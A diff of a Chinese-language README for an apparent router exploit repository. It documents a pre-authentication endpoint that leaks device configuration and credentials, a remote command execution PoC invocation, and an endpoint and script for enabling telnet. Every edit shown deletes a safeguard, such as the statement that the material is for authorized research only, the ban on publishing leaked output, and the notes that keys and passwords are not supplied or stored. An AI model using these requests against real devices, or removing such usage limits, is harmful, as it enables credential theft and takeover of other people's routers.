@@ -1,6 +1,6 @@
 # 接口说明
 
-所有路径相对于 `http://<router-ip>/`。以下内容仅用于授权设备研究。
+所有路径相对于 `http://<router-ip>/`。
 
 ## 预认证信息泄露
 
@@ -8,7 +8,7 @@
 GET /cgi-bin/ajax?ajaxmethod=get_web_config&_=<random>&token=<urlencoded UA>
 ```
 
-无需登录。返回内容可能包含设备配置和凭据，禁止公开实际输出。
+无需登录。返回内容包含设备配置和凭据。
 
 对应 PoC：
 
@@ -38,7 +38,7 @@ python3 poc/rce.py http://192.168.1.1 'uname -a'
 GET /telnet?enable=1&key=<device-specific-key>
 ```
 
-key 与设备相关，本仓库不提供。端口 23 已开启时不需要调用。
+key 与设备相关。端口 23 已开启时不需要调用。
 
 ```bash
 python3 poc/enable_telnet.py http://192.168.1.1 --key '<your-device-key>'
@@ -81,7 +81,7 @@ port=0
 sessionid=<sessionid>
 ```
 
-密码只从交互输入或环境变量读取，仓库不保存。
+密码从交互输入或环境变量读取。
 
 ## 交互式 telnet
 
